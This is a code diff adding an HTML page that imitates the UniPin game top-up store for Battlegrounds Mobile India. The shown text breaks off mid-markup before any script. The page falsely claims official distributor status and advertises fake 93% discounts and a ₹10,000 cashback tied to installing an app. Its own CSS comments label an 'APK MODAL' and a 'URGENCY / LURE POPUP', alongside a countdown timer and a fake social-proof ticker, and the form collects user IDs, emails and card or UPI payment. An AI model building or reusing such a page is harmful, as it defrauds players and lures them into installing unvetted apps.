@@ -1,0 +1,1330 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+	<meta charset="UTF-8" />
+	<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+	<title>UniPin - Battlegrounds Mobile India (Live)</title>
+	<style>
+		*{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;-webkit-tap-highlight-color:transparent}
+		html,body{overscroll-behavior-y:contain}
+		body{background:#0b1220;color:#fff;font-size:14px;padding-bottom:115px;-webkit-font-smoothing:antialiased}
+		.top-banner{background:linear-gradient(90deg,#f59211,#e67e00);color:#000;text-align:center;font-size:11px;font-weight:700;padding:7px 10px;display:flex;align-items:center;justify-content:center;gap:10px}
+		.flag{width:18px;height:12px;background:linear-gradient(to bottom,#ff9933 33%,#fff 33%,#fff 66%,#138808 66%);border-radius:2px;position:relative}
+		.flag::after{content:"•";position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);color:#000080;font-size:8px}
+		.lang-switch{background:#1e293b;color:#fff;border:none;padding:3px 10px;border-radius:4px;font-size:11px;font-weight:600;cursor:pointer}
+		header{background:#1a2332;display:flex;align-items:center;justify-content:space-between;padding:12px 14px;position:sticky;top:0;z-index:100;border-bottom:1px solid #2a3548}
+		.header-left{display:flex;align-items:center;gap:12px}
+		.menu-icon{font-size:22px;color:#94a3b8;cursor:pointer}
+		.logo{font-size:22px;font-weight:800;color:#fff}
+		.logo span{color:#f59211}
+		.header-right{display:flex;align-items:center;gap:14px}
+		.search-icon{font-size:18px;color:#94a3b8;cursor:pointer}
+		.profile-icon{width:28px;height:28px;background:#334155;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:14px;cursor:pointer}
+		.container{padding:12px;display:flex;flex-direction:column;gap:14px;max-width:480px;margin:0 auto;content-visibility:auto}
+
+		.game-banner{background:linear-gradient(135deg,#1a2332,#0b1220);border-radius:12px;padding:14px;display:flex;gap:12px;border:1px solid #2a3548}
+		.game-banner-img{width:72px;height:72px;border-radius:10px;background:#2a3548;flex-shrink:0;overflow:hidden;display:flex;align-items:center;justify-content:center}
+		.game-banner-img img{width:100%;height:100%;object-fit:cover;display:block}
+		.game-info h2{font-size:15px;font-weight:700;margin-bottom:2px}
+		.game-info .publisher{font-size:11px;color:#94a3b8;margin-bottom:6px}
+		.game-info .note{font-size:10px;color:#64748b;line-height:1.35;margin-bottom:8px}
+		.tags{display:flex;gap:6px;flex-wrap:wrap}
+		.tag{background:#2a3548;font-size:9px;padding:3px 7px;border-radius:4px;color:#cbd5e1;font-weight:500}
+		.tag.official{background:#f59211;color:#000;font-weight:700}
+
+		.card{background:#1a2332;border-radius:12px;padding:14px;border:1px solid #2a3548}
+		.promo-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:12px}
+		.promo-header h3{font-size:14px;font-weight:600}
+		.see-all{color:#f59211;font-size:12px;font-weight:600;cursor:pointer}
+		.promo-input-row{display:flex;gap:8px;margin-bottom:12px}
+		.promo-input-row input{flex:1;background:#0b1220;border:1px solid #2a3548;color:#fff;padding:11px 12px;border-radius:8px;font-size:13px;outline:none}
+		.promo-input-row input:focus{border-color:#f59211}
+		.promo-input-row button{background:#f59211;color:#000;border:none;padding:0 16px;border-radius:8px;font-weight:700;font-size:13px;cursor:pointer}
+		.promo-offer{background:linear-gradient(90deg,#2a1f0f,#1a2332);border:1px solid #f5921140;border-radius:10px;padding:12px;display:flex;justify-content:space-between;align-items:center;gap:10px}
+		.promo-offer-text{font-size:12px;font-weight:600;line-height:1.4}
+		.promo-offer-text span{color:#f59211}
+		.promo-offer button{background:#f59211;color:#000;border:none;padding:7px 14px;border-radius:6px;font-size:12px;font-weight:700;cursor:pointer;white-space:nowrap}
+
+		.promo-applied-banner{display:none;background:linear-gradient(90deg,#052e16,#14532d);border:1.5px solid #22c55e;border-radius:10px;padding:10px 12px;margin-bottom:10px;align-items:center;justify-content:space-between;gap:10px}
+		.promo-applied-banner.show{display:flex}
+		.promo-applied-banner .txt{font-size:12px;font-weight:700;color:#bbf7d0;line-height:1.4}
+		.promo-applied-banner .txt span{color:#22c55e;font-weight:900}
+		.promo-applied-banner .remove-btn{background:transparent;border:1.5px solid #22c55e;color:#22c55e;padding:5px 10px;border-radius:6px;font-size:11px;font-weight:800;cursor:pointer;white-space:nowrap}
+
+		.step-title{display:flex;align-items:center;gap:8px;font-size:14px;font-weight:600;margin-bottom:12px}
+		.step-num{background:#f59211;color:#000;width:22px;height:22px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:800;flex-shrink:0}
+		.info-link{color:#f59211;font-size:12px;margin-left:auto;cursor:pointer;font-weight:500}
+		.field{background:#0b1220;border:1px solid #2a3548;border-radius:8px;padding:12px 14px;margin-bottom:10px;display:flex;align-items:center;gap:10px}
+		.field.focus{border-color:#f59211}
+		.field label{font-size:12px;color:#94a3b8;min-width:55px}
+		.field input{background:transparent;border:none;color:#fff;font-size:14px;width:100%;outline:none}
+		.field input::placeholder{color:#475569}
+		.help-text{font-size:11px;color:#64748b;line-height:1.5;margin-top:4px}
+
+		.amount-list{display:flex;flex-direction:column;gap:8px}
+		.amount-item{background:#0b1220;border:1.5px solid #2a3548;border-radius:10px;padding:12px 14px;display:flex;align-items:center;gap:12px;cursor:pointer;position:relative}
+		.amount-item.selected{border-color:#f59211;background:#1a140c;box-shadow:0 0 0 1px #f59211}
+
+		.uc-icon {
+			width: 38px; height: 38px;
+			border-radius: 8px; flex-shrink: 0; overflow: hidden;
+			background-image: url('https://cdn.unipin.com/images/merchant_denominations/1731291274-icon-1725674668-icon-1725605001-icon-UC_Bundle_11zon.png');
+			background-size: contain; background-position: center;
+			background-repeat: no-repeat; background-color: transparent;
+		}
+
+		.amount-details{flex:1}
+		.amount-name{font-size:13px;font-weight:600;margin-bottom:3px}
+		.amount-price{font-size:13px;font-weight:700;display:flex;align-items:center;gap:6px;flex-wrap:wrap}
+		.amount-price .old{text-decoration:line-through;color:#64748b;font-size:11px;font-weight:500}
+		.amount-price .new{color:#22c55e;font-weight:800}
+		.amount-usd{font-size:10.5px;color:#94a3b8;margin-top:2px;font-weight:500}
+		.exclusive{position:absolute;top:8px;right:10px;background:#f59211;color:#000;font-size:9px;font-weight:800;padding:2px 7px;border-radius:10px}
+		.check{color:#f59211;font-size:18px;display:none;margin-left:4px}
+		.amount-item.selected .check{display:block}
+
+		.continue-btn-wrap { margin-top: 4px; }
+		.continue-btn {
+			width: 100%; height: 56px;
+			background: linear-gradient(135deg, #f59211 0%, #e67e00 100%);
+			border: none; border-radius: 12px; color: #000;
+			font-size: 15px; font-weight: 900; cursor: pointer;
+			display: flex; align-items: center; justify-content: center; gap: 8px;
+			letter-spacing: 0.3px; font-family: inherit;
+			box-shadow: 0 6px 18px rgba(245,146,17,0.4);
+		}
+		.continue-btn:active { transform: scale(.98); }
+		.continue-btn svg { width: 18px; height: 18px; }
+
+		.summary-box {
+			background: #0b1220; border: 1px dashed #2a3548;
+			border-radius: 10px; padding: 12px 14px;
+			margin-bottom: 12px; font-size: 12.5px; line-height: 1.6; color: #cbd5e1;
+		}
+		.summary-box .row { display: flex; justify-content: space-between; gap: 10px; }
+		.summary-box .row .lbl { color: #94a3b8; }
+		.summary-box .row .val { color: #fff; font-weight: 700; text-align: right; }
+		.summary-box .row.total { border-top: 1px dashed #2a3548; margin-top: 6px; padding-top: 6px; font-size: 14px; }
+		.summary-box .row.total .val { color: #f59211; }
+		.summary-box .row .val .old{text-decoration:line-through;color:#64748b;font-size:11px;margin-right:6px;font-weight:500}
+
+		.more-games-card { background: #1a2332; border-radius: 12px; padding: 16px; border: 1px solid #2a3548; }
+		.more-games-card h3 { font-size: 18px; font-weight: 700; margin-bottom: 16px; color: #fff; }
+		.game-card { background: transparent; border: none; width: 175px; display: flex; flex-direction: column; }
+		.game-card-img-wrap { position: relative; width: 100%; aspect-ratio: 1 / 1; border-radius: 8px; overflow: hidden; margin-bottom: 12px; background: #1a2332; }
+		.game-card-img-wrap img { width: 100%; height: 100%; object-fit: cover; border-radius: 8px; display: block; }
+		.new-badge { position: absolute; top: 6px; right: 6px; background: #f59211; color: #fff; font-size: 11px; font-weight: 700; padding: 4px 10px; border-radius: 4px; z-index: 2; }
+		.game-card-info h4 { font-size: 15px; font-weight: 700; color: #fff; margin-bottom: 2px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+		.game-card-info .sub { font-size: 12px; color: #94a3b8; margin-bottom: 8px; }
+		.game-card-info .price-row { display: flex; align-items: center; gap: 8px; margin-bottom: 8px; }
+		.game-card-info .price { color: #22c55e; font-weight: 700; font-size: 15px; }
+		.game-card-info .old { text-decoration: line-through; color: #64748b; font-size: 12px; }
+		.offer-tag { display: inline-block; background: #f59211; color: #000; font-size: 11px; font-weight: 600; padding: 4px 8px; border-radius: 4px; }
+
+		.support-title{font-size:15px;font-weight:700;margin-bottom:4px}
+		.support-sub{font-size:12px;color:#94a3b8;margin-bottom:12px}
+		.support-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+		.support-btn{background:#1a140c;border:1px solid #f59211;border-radius:10px;padding:18px 10px;display:flex;flex-direction:column;align-items:center;gap:8px;color:#fff;font-size:12px;font-weight:500;cursor:pointer;text-align:center}
+		.support-btn:active{background:#2a1f0f}
+		.support-btn.full{grid-column:span 2}
+		.support-btn .icon{font-size:22px;color:#f59211}
+
+		.company h4{color:#f59211;font-size:13px;margin-bottom:8px}
+		.company p{font-size:11px;color:#94a3b8;line-height:1.55;margin-bottom:8px}
+
+		.subscribe{background:#1a2332;border-radius:12px;padding:18px;text-align:center;border:1px solid #2a3548}
+		.subscribe h3{font-size:14px;margin-bottom:4px;letter-spacing:0.5px}
+		.subscribe p{font-size:12px;color:#94a3b8;margin-bottom:16px}
+		.socials{display:flex;justify-content:center;gap:16px;align-items:center}
+		.social-btn{width:42px;height:42px;border-radius:50%;display:flex;align-items:center;justify-content:center;cursor:pointer;text-decoration:none}
+		.social-btn:active{transform:scale(0.92)}
+		.social-btn svg{width:20px;height:20px;fill:#fff}
+		.social-fb{background:#1877F2}
+		.social-ig{background:radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%)}
+		.social-yt{background:#FF0000}
+		.social-dc{background:#5865F2}
+
+		.footer{text-align:center;padding:10px 0 20px;color:#64748b;font-size:11px;line-height:1.7}
+		.footer .logo-big{font-size:26px;font-weight:800;color:#fff;margin-bottom:8px}
+		.footer .logo-big span{color:#f59211}
+		.footer strong{color:#e2e8f0;font-size:12px}
+		.member-badges{display:flex;justify-content:center;gap:10px;margin:10px 0}
+		.member-badges span{background:#fff;color:#000;padding:4px 12px;border-radius:4px;font-weight:700;font-size:11px}
+
+		.bottom-bar{position:fixed;bottom:0;left:0;width:100%;background:#0b1220;border-top:1px solid #2a3548;z-index:1000}
+		.bottom-tabs{display:flex;border-bottom:1px solid #1a2332}
+		.bottom-tabs div{flex:1;text-align:center;padding:8px 4px;font-size:11px;color:#64748b;border-bottom:2px solid transparent;cursor:pointer}
+		.bottom-tabs div span{display:block;font-size:12px;font-weight:600;color:#f59211;margin-top:2px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+		.bottom-tabs div.active{color:#fff;border-bottom-color:#f59211}
+		.bottom-checkout{display:flex;align-items:center;justify-content:space-between;padding:10px 14px;gap:12px}
+		.price-display{font-size:20px;font-weight:800;color:#22c55e}
+		.price-display .old{text-decoration:line-through;color:#64748b;font-size:12px;font-weight:500;margin-right:4px}
+		.buy-btn{background:#f59211;color:#000;border:none;padding:12px 22px;border-radius:8px;font-weight:800;font-size:14px;cursor:pointer;flex-shrink:0}
+		.buy-btn:active{opacity:.9}
+
+		.toast{position:fixed;top:70px;left:50%;transform:translateX(-50%);background:#1a2332;border:1px solid #f59211;color:#fff;padding:12px 18px;border-radius:10px;font-size:13px;z-index:3000;opacity:0;pointer-events:none;transition:opacity .2s;max-width:90%;text-align:center;box-shadow:0 8px 30px rgba(0,0,0,.5)}
+		.toast.show{opacity:1}
+		.toast.success{border-color:#22c55e}
+		.toast.error{border-color:#ef4444}
+
+		.modal-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.8);display:none;align-items:center;justify-content:center;z-index:4000;padding:16px}
+		.modal-content{background:#1a2332;border:1px solid #f59211;border-radius:12px;width:100%;max-width:400px;padding:20px;box-shadow:0 10px 25px rgba(0,0,0,0.5)}
+		.modal-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:14px}
+		.modal-header h3{font-size:16px;color:#f59211}
+		.modal-close{background:none;border:none;color:#94a3b8;font-size:18px;cursor:pointer}
+		.modal-body{font-size:13px;color:#cbd5e1;line-height:1.6;margin-bottom:16px}
+		.modal-btn{background:#f59211;color:#000;border:none;width:100%;padding:10px;border-radius:6px;font-weight:700;cursor:pointer}
+
+		/* ==================== APK MODAL ==================== */
+		.apk-modal { max-width: 420px; border: 1.5px solid #f59211; }
+		.apk-header { text-align: center; margin-bottom: 18px; }
+		.apk-icon { font-size: 48px; margin-bottom: 8px; }
+		.apk-header h3 { font-size: 18px; color: #f59211; margin-bottom: 6px; }
+		.apk-sub { font-size: 12px; color: #94a3b8; line-height: 1.5; }
+		.apk-benefits {
+			background: #0b1220; border-radius: 10px; padding: 14px;
+			margin-bottom: 16px; display: flex; flex-direction: column; gap: 8px;
+		}
+		.benefit { font-size: 12.5px; color: #cbd5e1; font-weight: 500; }
+		.apk-download-btn {
+			width: 100%; height: 52px;
+			background: linear-gradient(135deg, #f59211 0%, #e67e00 100%);
+			border: none; border-radius: 10px; color: #000;
+			font-size: 15px; font-weight: 800; cursor: pointer;
+			display: flex; align-items: center; justify-content: center; gap: 8px;
+			box-shadow: 0 6px 18px rgba(245,146,17,0.4);
+			margin-bottom: 10px;
+		}
+		.apk-download-btn:active { transform: scale(.98); }
+		.apk-help { text-align: center; font-size: 11px; color: #64748b; margin-bottom: 12px; }
+		.apk-later {
+			width: 100%; background: transparent; border: 1px solid #2a3548;
+			color: #94a3b8; padding: 10px; border-radius: 8px;
+			font-size: 13px; font-weight: 600; cursor: pointer;
+		}
+		.apk-later:active { background: #0b1220; }
+
+		/* ==================== URGENCY / LURE POPUP ==================== */
+		.urgency-popup {
+			position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+			z-index: 5000; display: none; align-items: center;
+			justify-content: center; padding: 16px;
+			animation: fadeIn 0.3s;
+		}
+		.urgency-popup.active { display: flex; }
+		@keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+		.urgency-content {
+			background: linear-gradient(160deg, #2a1f0f 0%, #1a2332 100%);
+			border: 2px solid #f59211; border-radius: 16px;
+			max-width: 420px; width: 100%; padding: 24px 20px;
+			text-align: center; position: relative;
+			box-shadow: 0 0 60px rgba(245,146,17,0.5);
+			animation: popIn 0.5s cubic-bezier(0.34, 1.56, 0.64, 1);
+			max-height: 90vh; overflow-y: auto;
+		}
+		@keyframes popIn {
+			from { transform: scale(0.7) translateY(30px); opacity: 0; }
+			to { transform: scale(1) translateY(0); opacity: 1; }
+		}
+		.urgency-close {
+			position: absolute; top: 10px; right: 10px;
+			background: rgba(255,255,255,0.1); border: none;
+			color: #94a3b8; width: 30px; height: 30px;
+			border-radius: 50%; font-size: 18px; cursor: pointer;
+			display: flex; align-items: center; justify-content: center;
+		}
+		.urgency-close:hover { color: #fff; background: rgba(255,255,255,0.2); }
+
+		.urgency-flame {
+			font-size: 56px; margin-bottom: 8px;
+			animation: flamePulse 1.5s infinite;
+		}
+		@keyframes flamePulse {
+			0%, 100% { transform: scale(1); }
+			50% { transform: scale(1.15); }
+		}
+		.urgency-title {
+			font-size: 22px; font-weight: 900; color: #f59211;
+			margin-bottom: 6px; letter-spacing: 0.5px;
+			text-shadow: 0 0 20px rgba(245,146,17,0.5);
+			line-height: 1.25;
+		}
+		.urgency-title span { color: #22c55e; }
+		.urgency-desc {
+			font-size: 13px; color: #cbd5e1; line-height: 1.6;
+			margin-bottom: 16px; padding: 0 6px;
+		}
+		.urgency-desc b { color: #fbbf24; }
+
+		.urgency-cash-badge {
+			background: linear-gradient(135deg, #22c55e 0%, #15803d 100%);
+			color: #fff; font-size: 26px; font-weight: 900;
+			padding: 14px; border-radius: 12px;
+			margin-bottom: 16px;
+			box-shadow: 0 0 30px rgba(34,197,94,0.6);
+			text-shadow: 0 2px 8px rgba(0,0,0,0.3);
+			animation: glow 2s infinite;
+		}
+		@keyframes glow {
+			0%, 100% { box-shadow: 0 0 30px rgba(34,197,94,0.6); }
+			50% { box-shadow: 0 0 50px rgba(34,197,94,1); }
+		}
+		.urgency-cash-badge small {
+			display: block; font-size: 11px; font-weight: 600;
+			opacity: 0.9; margin-top: 4px; letter-spacing: 1px;
+		}
+
+		.urgency-timer {
+			background: #0b1220; border: 1.5px dashed #ef4444;
+			border-radius: 10px; padding: 10px 12px;
+			margin-bottom: 16px;
+		}
+		.urgency-timer-label {
+			font-size: 10.5px; color: #ef4444; font-weight: 700;
+			text-transform: uppercase; letter-spacing: 1px;
+			margin-bottom: 4px;
+		}
+		.urgency-timer-clock {
+			font-size: 26px; font-weight: 900; color: #fff;
+			font-variant-numeric: tabular-nums;
+			letter-spacing: 3px;
+		}
+		.urgency-timer-clock.warning { color: #ef4444; animation: blink 1s infinite; }
+		@keyframes blink { 50% { opacity: 0.5; } }
+
+		.urgency-benefits {
+			background: rgba(34,197,94,0.1);
+			border: 1px solid rgba(34,197,94,0.3);
+			border-radius: 10px; padding: 12px;
+			margin-bottom: 16px;
+			display: flex; flex-direction: column; gap: 8px;
+			text-align: left;
+		}
+		.urgency-benefit {
+			font-size: 12.5px; color: #bbf7d0; font-weight: 600;
+			display: flex; align-items: center; gap: 8px;
+		}
+		.urgency-benefit::before {
+			content: "✅"; font-size: 14px; flex-shrink: 0;
+		}
+
+		.urgency-social-proof {
+			font-size: 11px; color: #94a3b8;
+			margin-bottom: 14px; padding: 8px 10px;
+			background: rgba(0,0,0,0.3); border-radius: 8px;
+			line-height: 1.5;
+		}
+		.urgency-social-proof b { color: #fbbf24; }
+
+		.urgency-install-btn {
+			width: 100%; height: 56px;
+			background: linear-gradient(135deg, #22c55e 0%, #15803d 100%);
+			border: none; border-radius: 12px; color: #fff;
+			font-size: 16px; font-weight: 900;
+			cursor: pointer; display: flex;
+			align-items: center; justify-content: center;
+			gap: 8px; margin-bottom: 10px;
+			box-shadow: 0 6px 20px rgba(34,197,94,0.5);
+			letter-spacing: 0.5px;
+			animation: installPulse 2s infinite;
+		}
+		@keyframes installPulse {
+			0%, 100% { transform: scale(1); }
+			50% { transform: scale(1.02); }
+		}
+		.urgency-install-btn:active { transform: scale(.97); }
+
+		.urgency-skip {
+			background: transparent; border: none;
+			color: #64748b; font-size: 11.5px;
+			cursor: pointer; padding: 8px;
+			text-decoration: underline;
+		}
+		.urgency-skip:hover { color: #94a3b8; }
+
+		/* Social proof ticker */
+		.social-ticker {
+			position: fixed; bottom: 130px; left: 12px;
+			background: rgba(26,35,50,0.95);
+			border: 1px solid #22c55e; border-radius: 10px;
+			padding: 8px 12px; font-size: 11px; color: #fff;
+			max-width: 240px; z-index: 500;
+			display: none; align-items: center; gap: 8px;
+			box-shadow: 0 4px 16px rgba(0,0,0,0.5);
+			animation: slideInLeft 0.4s;
+		}
+		.social-ticker.show { display: flex; }
+		@keyframes slideInLeft {
+			from { transform: translateX(-120%); opacity: 0; }
+			to { transform: translateX(0); opacity: 1; }
+		}
+		.social-ticker-icon { font-size: 18px; flex-shrink: 0; }
+		.social-ticker-text { font-weight: 600; line-height: 1.4; }
+		.social-ticker-text b { color: #22c55e; }
+
+		/* Top hype strip on banner */
+		.hype-strip {
+			background: linear-gradient(90deg, #ef4444, #f59211, #ef4444);
+			background-size: 200% 100%;
+			color: #fff; text-align: center;
+			font-size: 11px; font-weight: 800;
+			padding: 6px 10px;
+			animation: hypeScroll 3s linear infinite;
+			letter-spacing: 0.5px;
+		}
+		@keyframes hypeScroll {
+			0% { background-position: 0% 50%; }
+			100% { background-position: 200% 50%; }
+		}
+	</style>
+</head>
+<body>
+
+	<!-- HYPE STRIP -->
+	<div class="hype-strip" id="hypeStrip">
+		🔥 SIRF AAJ: ₹10,000 CASHBACK + 93% OFF — APP INSTALL KARKE HI MILEGA! 🔥
+	</div>
+
+	<div class="top-banner">
+		INSTANT TOP UP! INSTANT PLAY!
+		<div class="flag"></div>
+		<button class="lang-switch" onclick="toggleLang()">EN</button>
+	</div>
+
+	<header>
+		<div class="header-left">
+			<span class="menu-icon" onclick="openMenuModal()">☰</span>
+			<div class="logo">Uni<span>Pin</span></div>
+		</div>
+		<div class="header-right">
+			<span class="search-icon" onclick="openSearchModal()">🔍</span>
+			<div class="profile-icon" onclick="openProfileModal()">👤</div>
+		</div>
+	</header>
+
+	<div class="container">
+
+		<!-- BIG LURE BANNER -->
+		<div style="background:linear-gradient(135deg,#22c55e 0%,#15803d 100%);border-radius:12px;padding:14px;text-align:center;box-shadow:0 6px 20px rgba(34,197,94,0.4);position:relative;overflow:hidden;">
+			<div style="position:absolute;top:-20px;right:-20px;font-size:80px;opacity:0.15;">🎁</div>
+			<div style="font-size:12px;font-weight:700;color:#bbf7d0;letter-spacing:1px;margin-bottom:4px;">🎉 LIMITED TIME OFFER 🎉</div>
+			<div style="font-size:26px;font-weight:900;color:#fff;text-shadow:0 2px 8px rgba(0,0,0,0.3);margin-bottom:4px;">₹10,000 CASHBACK</div>
+			<div style="font-size:12px;color:#dcfce7;font-weight:600;margin-bottom:10px;">+ 93% OFF on BGMI UC — App Install कर्के ही पाएं</div>
+			<button onclick="openUrgencyPopup()" style="background:#fff;color:#15803d;border:none;padding:10px 24px;border-radius:8px;font-size:14px;font-weight:900;cursor:pointer;box-shadow:0 4px 12px rgba(0,0,0,0.2);">
+				⬇️ CLAIM NOW
+			</button>
+		</div>
+
+		<div class="game-banner">
+			<div class="game-banner-img">
+				<img src="https://cdn.unipin.com/images/icon_product_pages/1702624882-icon-BGMI_AppIcon_11zon.png" alt="BGMI" loading="lazy" decoding="async">
+			</div>
+			<div class="game-info">
+				<h2>Battlegrounds Mobile India</h2>
+				<div class="publisher">KRAFTON India</div>
+				<div class="note">
+					*BGMI UC Recharged from UniPin will only reflect once you restart the game after completing the purchase!
+				</div>
+				<div class="tags">
+					<span class="tag official">Official Distributor</span>
+					<span class="tag">Instant Top-Up</span>
+					<span class="tag" style="background:#22c55e;color:#000;font-weight:800;">UP TO 93% OFF</span>
+				</div>
+			</div>
+		</div>
+
+		<!-- COUPON / PROMO -->
+		<div class="card">
+			<div class="promo-header">
+				<h3>Coupon & Deals</h3>
+				<span class="see-all" onclick="openPromosModal()">See All ></span>
+			</div>
+			<div class="promo-applied-banner" id="promoAppliedBanner">
+				<div class="txt">✅ Coupon <span id="appliedCouponName">AUTO93</span> applied! <span>93% OFF</span> on all packs.</div>
+				<button class="remove-btn" onclick="removePromo()">Remove</button>
+			</div>
+			<div class="promo-input-row">
+				<input type="text" id="promoInput" placeholder="Coupon auto-applied (AUTO93)" oninput="onCouponTyped()" />
+				<button onclick="applyPromo()">Apply</button>
+			</div>
+			<div class="promo-offer">
+				<div class="promo-offer-text">
+					🎁 <span>Diwali Utsav</span> - Get Flat 93% OFF<br />on BGMI UC with coupon
+				</div>
+				<button onclick="applyPromoCode('DIWALI93')">Apply</button>
+			</div>
+		</div>
+
+		<!-- STEP 1 -->
+		<div class="card" id="sec-userid">
+			<div class="step-title">
+				<span class="step-num">1</span> Enter Account Details
+				<span class="info-link" onclick="showHelpModal()">ⓘ Where To Find?</span>
+			</div>
+			<div class="field">
+				<label>User ID</label>
+				<input type="text" id="userId" placeholder="e.g. 58000001411" maxlength="15" oninput="debouncedRefresh()" />
+			</div>
+			<div class="field">
+				<label>Email</label>
+				<input type="email" id="userEmail" placeholder="Enter your email" oninput="debouncedRefresh()" />
+			</div>
+			<div class="help-text">
+				To find your User ID, click on your avatar in the top-left corner of the screen. Your User ID will be displayed above your avatar picture.
+			</div>
+		</div>
+
+		<!-- STEP 2 -->
+		<div class="card" id="sec-amount">
+			<div class="step-title">
+				<span class="step-num">2</span> Select Amount
+			</div>
+			<div class="amount-list" id="amountList">
+				<div class="amount-item" data-name="800 UC + 100 Bonus UC" data-price="1000" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">800 UC + 100 Bonus UC</div>
+						<div class="amount-price">
+							<span class="old">INR 1,000.00</span>
+							<span class="new">INR 70.00</span>
+						</div>
+						<div class="amount-usd">≈ $0.84 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="3200 UC + 950 Bonus UC" data-price="4000" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">3200 UC + 950 Bonus UC</div>
+						<div class="amount-price">
+							<span class="old">INR 4,000.00</span>
+							<span class="new">INR 280.00</span>
+						</div>
+						<div class="amount-usd">≈ $3.36 USD</div>
+					</div>
+					<span class="exclusive">Exclusive</span>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="8000 UC + 2800 Bonus UC" data-price="10000" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">8000 UC + 2800 Bonus UC</div>
+						<div class="amount-price">
+							<span class="old">INR 10,000.00</span>
+							<span class="new">INR 700.00</span>
+						</div>
+						<div class="amount-usd">≈ $8.40 USD</div>
+					</div>
+					<span class="exclusive">Exclusive</span>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item selected" data-name="BGMI - 60 UC" data-price="75" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 60 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 75.00</span>
+							<span class="new">INR 5.25</span>
+						</div>
+						<div class="amount-usd">≈ $0.06 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="BGMI - 325 UC" data-price="380" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 325 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 380.00</span>
+							<span class="new">INR 26.60</span>
+						</div>
+						<div class="amount-usd">≈ $0.32 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="BGMI - 660 UC" data-price="750" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 660 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 750.00</span>
+							<span class="new">INR 52.50</span>
+						</div>
+						<div class="amount-usd">≈ $0.63 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="BGMI - 1800 UC" data-price="1900" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 1800 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 1,900.00</span>
+							<span class="new">INR 133.00</span>
+						</div>
+						<div class="amount-usd">≈ $1.60 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="BGMI - 3850 UC" data-price="3800" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 3850 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 3,800.00</span>
+							<span class="new">INR 266.00</span>
+						</div>
+						<div class="amount-usd">≈ $3.19 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+				<div class="amount-item" data-name="BGMI - 8100 UC" data-price="7500" onclick="selectAmount(this)">
+					<div class="uc-icon"></div>
+					<div class="amount-details">
+						<div class="amount-name">BGMI - 8100 UC</div>
+						<div class="amount-price">
+							<span class="old">INR 7,500.00</span>
+							<span class="new">INR 525.00</span>
+						</div>
+						<div class="amount-usd">≈ $6.30 USD</div>
+					</div>
+					<span class="check">✔</span>
+				</div>
+			</div>
+		</div>
+
+		<!-- STEP 3 -->
+		<div class="card" id="sec-payment">
+			<div class="step-title">
+				<span class="step-num">3</span> Review & Proceed to Payment
+			</div>
+			<div class="summary-box" id="summaryBox">
+				<div class="row"><span class="lbl">Game</span><span class="val">Battlegrounds Mobile India</span></div>
+				<div class="row"><span class="lbl">User ID</span><span class="val" id="sumUserId">—</span></div>
+				<div class="row"><span class="lbl">Email</span><span class="val" id="sumEmail">—</span></div>
+				<div class="row"><span class="lbl">Item</span><span class="val" id="sumItem">BGMI - 60 UC</span></div>
+				<div class="row"><span class="lbl">Coupon</span><span class="val" id="sumPromo">AUTO93</span></div>
+				<div class="row total"><span class="lbl">Total Payable</span><span class="val" id="sumTotal">INR 5.25</span></div>
+			</div>
+			<div class="continue-btn-wrap">
+				<button type="button" class="continue-btn" onclick="proceedToPayment()">
+					Proceed to Payment (UPI / Card)
+					<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+				</button>
+			</div>
+			<div class="help-text" style="text-align:center; margin-top:10px;">
+				Secure UPI / Debit / Credit Card payment on the next screen.
+			</div>
+		</div>
+
+		<!-- MORE GAMES -->
+		<div class="more-games-card">
+			<h3>More KRAFTON India Games</h3>
+			<div class="game-card">
+				<div class="game-card-img-wrap">
+					<span class="new-badge">New</span>
